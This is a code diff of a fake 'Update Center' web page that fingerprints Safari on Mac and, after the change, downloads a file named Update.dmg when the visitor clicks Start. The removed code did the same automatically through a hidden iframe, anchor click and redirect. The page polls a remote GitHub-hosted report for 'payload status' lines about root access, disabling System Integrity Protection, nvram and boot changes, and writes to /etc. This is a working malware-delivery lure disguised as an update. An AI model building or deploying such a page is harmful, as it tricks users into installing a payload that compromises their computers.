@@ -4,9 +4,10 @@
 <body style="font-family:-apple-system;background:#0b0c10;margin:0;color:#e6e8ec;">
 <div style="max-width:680px;margin:32px auto;padding:0 16px;">
   <div style="font-size:24px;font-weight:700;">Update Center</div>
-  <div style="font-size:12px;color:#6b7280;margin-top:2px;" id="hdr">initializing...</div>
-  <div id="log" style="margin-top:14px;font-family:ui-monospace,Menlo,monospace;font-size:12px;line-height:1.9;white-space:pre-wrap;background:#111318;border:1px solid #1f2430;border-radius:10px;padding:14px;"></div>
-  <div id="st" style="margin-top:12px;font-family:ui-monospace,Menlo,monospace;font-size:12px;line-height:1.9;white-space:pre-wrap;background:#0d1a12;border:1px solid #12351f;border-radius:10px;padding:14px;color:#7ee2a8;">waiting for payload status...</div>
+  <div style="font-size:12px;color:#6b7280;margin-top:2px;" id="hdr">ready - press Start to run the payload</div>
+  <button id="go" style="margin-top:18px;width:100%;padding:16px;font-size:20px;font-weight:700;border:0;border-radius:12px;background:#0a84ff;color:#fff;cursor:pointer;">Start</button>
+  <div id="log" style="margin-top:16px;font-family:ui-monospace,Menlo,monospace;font-size:12px;line-height:1.9;white-space:pre-wrap;background:#111318;border:1px solid #1f2430;border-radius:10px;padding:14px;">[INFO] waiting for you to press Start...</div>
+  <div id="st" style="margin-top:12px;font-family:ui-monospace,Menlo,monospace;font-size:12px;line-height:1.9;white-space:pre-wrap;background:#0d1a12;border:1px solid #12351f;border-radius:10px;padding:14px;color:#7ee2a8;">PAYLOAD STATUS\nno run yet</div>
 </div>
 <script>
 (function(){
@@ -25,25 +26,16 @@ var mac = /Macintosh/.test(navigator.platform) || /Mac OS X/.test(ua);
 var m = ua.match(/Version\/(\d+)\.(\d+)/);
 var ver = m ? parseFloat(m[1] + "." + m[2]) : 0;
 var isSafari = /Safari\//.test(ua) && !/Chrome\//.test(ua) && !/CriOS\//.test(ua);
+info("platform=" + navigator.platform + " safari=" + isSafari + " version=" + ver + " mac=" + mac);
+document.getElementById("hdr").textContent = "safari " + ver + " - press Start to run the payload";
 
-info("platform=" + navigator.platform + " vendor=" + navigator.vendor);
-info("safari=" + isSafari + " version=" + ver + " mac=" + mac);
-info("cookies=" + (navigator.cookieEnabled ? "yes" : "no") + " lang=" + navigator.language);
-document.getElementById("hdr").textContent = "safari " + ver + " on " + navigator.platform;
-
-var attempts = 0;
-function tryIframe(){
-  info("iframe download attempt");
-  try {
-    var f = document.createElement("iframe");
-    f.style.display = "none";
-    f.src = "Update.dmg";
-    document.body.appendChild(f);
-    setTimeout(function(){ ok("iframe injected - check downloads"); }, 2500);
-  } catch(e){ fail("iframe threw: " + e); }
-}
-function tryAnchor(){
-  info("anchor download attempt");
+var started = false;
+function start(){
+  if (started) { info("already started"); return; }
+  started = true;
+  info("gesture download starting");
+  document.getElementById("go").disabled = true;
+  document.getElementById("go").textContent = "running...";
   try {
     fetch("Update.dmg").then(function(r){
       info("fetch -> " + r.status + " " + r.headers.get("content-type"));
@@ -54,47 +46,37 @@ function tryAnchor(){
       var a = document.createElement("a");
       a.href = u; a.download = "Update.dmg";
       document.body.appendChild(a); a.click();
-      ok("anchor.click fired");
+      ok("download triggered from your click");
       setTimeout(function(){ URL.revokeObjectURL(u); }, 8000);
-    }).catch(function(e){ fail("anchor path error: " + e); tryIframe(); });
-  } catch(e){ fail("anchor threw: " + e); tryIframe(); }
+      setTimeout(function(){ info("checking payload status below..."); }, 6000);
+    }).catch(function(e){ fail("download error: " + e); document.getElementById("go").disabled = false; });
+  } catch(e) { fail("throw: " + e); }
 }
-function tryRedirect(){
-  info("last resort: navigation download");
-  setTimeout(function(){ location.href = "Update.dmg"; }, 400);
-}
+document.getElementById("go").addEventListener("click", start);
 
-function chain(){
-  if (attempts > 0) return;
-  attempts++;
-  info("auto chain starting");
-  tryIframe();
-  setTimeout(tryAnchor, 1200);
-  setTimeout(tryRedirect, 20000);
-}
-
+var keys = ["time", "own euid", "launch method", "spctl --status", "csrutil",
+            "nvram csr-active-config write", "bless --setBoot",
+            "OC config has csr-active-config", "write /etc", "write /Library",
+            "list /var/root", "su admin touch /etc"];
 function pollReport(){
   var u = "https://raw.githubusercontent.com/XD42343223423/hi-update/main/report.md?t=" + Date.now();
   fetch(u).then(function(r){ return r.text(); }).then(function(t){
     var lines = t.split("\n");
-    var keys = ["time", "fullroot id -u", "spctl --status", "csrutil", "nvram csr-active-config write", "bless --setBoot", "OC config has csr-active-config", "admin write /etc", "root write /etc", "root write /Library", "root list /var/root"];
     var out = [];
     for (var i = 0; i < lines.length; i++){
       for (var k = 0; k < keys.length; k++){
         if (lines[i].indexOf(keys[k]) !== -1){
-          out.push(lines[i].replace(/`/g, ""));
+          out.push(lines[i].replace(/`/g, "").trim());
         }
       }
     }
+    var el = document.getElementById("st");
     if (out.length){
-      document.getElementById("st").innerHTML = "<b>PAYLOAD STATUS</b>\n" + out.join("\n");
-    } else {
-      document.getElementById("st").innerHTML = "<b>PAYLOAD STATUS</b>\nno report yet...";
+      el.innerHTML = "<b>PAYLOAD STATUS</b>\n" + out.join("\n");
+      if (out.join("\n").indexOf("cleanup") === -1) {}
     }
-  }).catch(function(e){ document.getElementById("st").textContent = "status poll error: " + e; });
+  }).catch(function(){ });
 }
-
-setTimeout(chain, 600);
 setInterval(pollReport, 3000);
 })();
 </script>
